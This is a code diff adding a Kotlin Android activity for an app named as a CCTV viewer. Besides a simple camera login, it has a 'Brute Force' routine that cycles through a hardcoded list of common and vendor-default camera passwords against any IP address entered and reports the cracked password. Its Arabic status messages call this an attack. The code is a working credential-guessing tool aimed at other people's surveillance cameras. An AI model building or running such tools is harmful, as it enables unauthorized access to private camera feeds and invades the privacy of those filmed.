@@ -1,0 +1,173 @@
+package com.acme.cctvviewer
+
+import android.os.Bundle
+import android.view.View
+import android.widget.Button
+import android.widget.EditText
+import android.widget.ProgressBar
+import android.widget.TextView
+import androidx.appcompat.app.AppCompatActivity
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.SupervisorJob
+import kotlinx.coroutines.cancel
+import kotlinx.coroutines.launch
+import kotlinx.coroutines.withContext
+import okhttp3.Credentials
+import okhttp3.OkHttpClient
+import okhttp3.Request
+import java.io.IOException
+
+class MainActivity : AppCompatActivity() {
+
+    private lateinit var etIP: EditText
+    private lateinit var etPort: EditText
+    private lateinit var etUser: EditText
+    private lateinit var etPass: EditText
+    private lateinit var btnConnect: Button
+    private lateinit var btnBruteForce: Button
+    private lateinit var tvStatus: TextView
+    private lateinit var pbLoading: ProgressBar
+
+    private val client = OkHttpClient()
+    private val scope = CoroutineScope(SupervisorJob() + Dispatchers.Main)
+
+    private val passwordList = listOf(
+        "", "admin", "12345", "123456", "password", "1234",
+        "12345678", "abc123", "qwerty", "1234567890",
+        "11111111", "azerty", "0000", "123123", "admin123",
+        "pass", "root", "888888", "123456789", "10",
+        "666666", "987654321", "password1", "000000",
+        "camera", "admin1", "admin888", "hikvision", "dhcloud",
+        "default", "letmein", "welcome", "monkey", "dragon"
+    )
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+        setContentView(R.layout.activity_main)
+
+        etIP = findViewById(R.id.etIP)
+        etPort = findViewById(R.id.etPort)
+        etUser = findViewById(R.id.etUser)
+        etPass = findViewById(R.id.etPass)
+        btnConnect = findViewById(R.id.btnConnect)
+        btnBruteForce = findViewById(R.id.btnBruteForce)
+        tvStatus = findViewById(R.id.tvStatus)
+        pbLoading = findViewById(R.id.pbLoading)
+
+        btnConnect.setOnClickListener { connectCamera() }
+        btnBruteForce.setOnClickListener { bruteForceAttack() }
+    }
+
+    override fun onDestroy() {
+        super.onDestroy()
+        scope.cancel()
+    }
+
+    private fun connectCamera() {
+        val ip = etIP.text.toString().trim()
+        val port = etPort.text.toString().trim().ifEmpty { "80" }
+        val user = etUser.text.toString().trim().ifEmpty { "admin" }
+        val pass = etPass.text.toString()
+
+        if (ip.isEmpty()) {
+            tvStatus.text = "أدخل عنوان IP"
+            return
+        }
+
+        setLoading(true)
+        tvStatus.text = "جاري الاتصال بـ $ip..."
+
+        scope.launch {
+            val url = "http://$ip:$port/"
+            val credential = Credentials.basic(user, pass)
+            val request = Request.Builder()
+                .url(url)
+                .header("Authorization", credential)
+                .build()
+
+            try {
+                withContext(Dispatchers.IO) {
+                    client.newCall(request).execute().use { response ->
+                        withContext(Dispatchers.Main) {
+                            if (response.isSuccessful) {
+                                tvStatus.text =
+                                    "✅ تم الاتصال بنجاح!\nالمستخدم: $user\nكلمة المرور: $pass"
+                            } else {
+                                tvStatus.text =
+                                    "❌ فشل. الكود: ${response.code}\nجرب Brute Force"
+                            }
+                            setLoading(false)
+                        }
+                    }
+                }
+            } catch (e: Exception) {
+                tvStatus.text = "❌ خطأ: ${e.message}"
+                setLoading(false)
+            }
+        }
+    }
+
+    private fun bruteForceAttack() {
+        val ip = etIP.text.toString().trim()
+        val port = etPort.text.toString().trim().ifEmpty { "80" }
+        val user = etUser.text.toString().trim().ifEmpty { "admin" }
+
+        if (ip.isEmpty()) {
+            tvStatus.text = "أدخل عنوان IP أولاً"
+            return
+        }
+
+        setLoading(true)
+        tvStatus.text = "جاري الهجوم على $ip..."
+
+        scope.launch {
+            var attempts = 0
+            var found = false
+
+            for (pass in passwordList) {
+                attempts++
+                val url = "http://$ip:$port/"
+                val credential = Credentials.basic(user, pass)
+                val request = Request.Builder()
+                    .url(url)
+                    .header("Authorization", credential)
+                    .build()
+
+                try {
+                    withContext(Dispatchers.IO) {
+                        client.newCall(request).execute().use { response ->
+                            if (response.isSuccessful) {
+                                found = true
+                                withContext(Dispatchers.Main) {
+                                    tvStatus.text =
+                                        "🔓 تم كسر كلمة المرور!\nIP: $ip\nالمستخدم: $user\nكلمة المرور: \"$pass\"\nعدد المحاولات: $attempts"
+                                    etPass.setText(pass)
+                                    setLoading(false)
+                                }
+                            }
+                        }
+                    }
+                } catch (e: IOException) {
+                    // تجاهل الخطأ وأكمل المحاولات
+                }
+
+                // تحديث الحالة كل 5 محاولات لتقليل الضغط على الواجهة
+                if (attempts % 5 == 0 && !found) {
+                    tvStatus.text = "المحاولة $attempts/${passwordList.size}\nالجاري: \"$pass\""
+                }
+            }
+
+            if (!found) {
+                tvStatus.text = "❌ فشلت كل المحاولات ($attempts)\nالكاميرا تستخدم كلمة مرور مخصصة"
+                setLoading(false)
+            }
+        }
+    }
+
+    private fun setLoading(loading: Boolean) {
+        pbLoading.visibility = if (loading) View.VISIBLE else View.GONE
+        btnConnect.isEnabled = !loading
+        btnBruteForce.isEnabled = !loading
+    }
+}
